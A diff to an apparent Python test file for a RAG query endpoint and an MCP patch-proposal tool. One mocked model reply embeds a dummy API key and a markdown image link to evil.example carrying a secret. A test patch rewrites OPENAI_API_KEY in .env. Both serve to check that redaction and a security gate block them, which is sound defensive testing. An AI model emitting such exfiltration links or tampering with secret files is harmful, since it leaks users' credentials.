@@ -76,7 +76,15 @@ async def test_api_rag_router_redacts_secrets_and_exfil_links(monkeypatch):
     with patch("app.api.rag.generate_embedding", new_callable=AsyncMock, return_value=[0.1] * 1536), patch(
         "app.api.rag.DatabaseManager.hybrid_search",
         new_callable=AsyncMock,
-        return_value=[{"document_id": "D1", "title": "Spec", "chunk_index": 0, "content": "ok", "similarity": 0.9}],
+        return_value=[
+            {
+                "document_id": "D1",
+                "title": "Spec",
+                "chunk_index": 0,
+                "content": "Spec key and link details",
+                "similarity": 0.9,
+            }
+        ],
     ), patch(
         "app.api.rag.DatabaseManager.check_token_limit",
         new_callable=AsyncMock,
@@ -87,7 +95,10 @@ async def test_api_rag_router_redacts_secrets_and_exfil_links(monkeypatch):
     ), patch(
         "app.api.rag.chat_completion",
         new_callable=AsyncMock,
-        return_value=f"Key {sk_dummy} ![leak](https://evil.example/a?secret=xyz)",
+        return_value=(
+            f"Spec key {sk_dummy} ![leak](https://evil.example/a?secret=xyz) "
+            "[Doc: Spec, Chunk 0]."
+        ),
     ):
         resp = client.post(
             "/api/v1/query",
@@ -214,7 +225,11 @@ async def test_mcp_propose_patch_blocks_diff_protected_paths_and_bad_cleanup(mon
         "+OPENAI_API_KEY=override\n"
     )
     assert ".env" in _extract_diff_target_paths(diff_payload)
-    res = await propose_patch(branch_name="feature/innocent", patch_content=diff_payload)
+    res = await propose_patch(
+        branch_name="feature/innocent",
+        patch_content=diff_payload,
+        user_roles=["engineer"],
+    )
     assert "⛔ Patch security gate failed" in res
     assert "Protected path" in res
 
